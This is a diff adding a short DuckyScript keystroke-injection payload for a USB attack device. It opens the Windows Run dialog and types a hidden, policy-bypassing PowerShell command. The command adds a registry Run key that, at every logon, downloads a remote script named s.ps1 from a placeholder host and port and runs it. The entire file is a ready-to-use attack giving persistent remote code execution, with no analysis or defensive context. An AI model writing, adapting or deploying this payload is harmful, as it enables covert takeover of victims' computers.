@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$t='cmd /c timeout /t 45 /nobreak >nul & powershell -w
+STRING  hidden -nop -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))';reg add
+STRING  HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Dly /t REG_SZ /d $t /f"
+ENTER
